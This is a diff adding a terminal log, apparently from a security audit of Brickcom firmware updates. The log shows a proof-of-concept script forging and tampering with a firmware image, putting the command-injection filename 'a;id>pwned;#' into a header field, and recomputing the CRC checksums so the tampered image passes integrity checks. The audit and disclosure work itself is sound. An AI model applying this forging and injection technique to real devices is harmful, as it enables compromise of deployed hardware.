@@ -1,0 +1,18 @@
+$ sha256sum FW_Brickcom.img
+bc6e4cee983eacaf5a3de2bf2124f981dd5f1fb8be26f4f9349c3b5564c5cba8  ~/FirmwareUpdateAudit/downloads/batch_06/brickcom/FW_Brickcom.img
+
+$ python3 -I poc/make_poc.py forge _work/poc/poc_fw.img
+forged _work/poc/poc_fw.img: 2153 bytes, type=0x1 (kernel->mtd1), filename='a;id>pwned;#', imagesz=2092, sub crc32=0x9CDCC07C, main crc32=0x56B3F873
+$ python3 -I poc/make_poc.py break _work/poc/poc_fw.img _work/poc/poc_badcrc.img
+wrote _work/poc/poc_badcrc.img: payload byte @0x78 flipped, CRC fields left untouched
+$ python3 -I poc/make_poc.py tamper FW_Brickcom.img _work/poc/vendor_tampered.img
+kernel payload byte @0x2988F7: 0x00 -> 0xFF
+kernel filename @0x48: 'uImage_kernel' -> 'a;id>pwned;#'
+wrote _work/poc/vendor_tampered.img (18052801 bytes): kernel sub crc32=0xF19CC055, main crc32=0x0AEDF589
+
+$ sha256sum of the regenerated images (build is deterministic)
+a7e2051110bbbadf407b1fe74554a555d4ac97cd19e55eeca8bc8b54ed0e9f95  poc_fw.img
+3cd7f93505b13b5e7a8760c2af325b864aae371cfbec09c6f7692f281dac3058  poc_badcrc.img
+bc70a85d9d84cdd28147606bb36094d74e35b0a7abd1ab0fd5b045d6dacf5cb9  vendor_tampered.img
+$ cmp -l FW_Brickcom.img vendor_tampered.img | wc -l   (bytes that differ from the vendor image)
+21
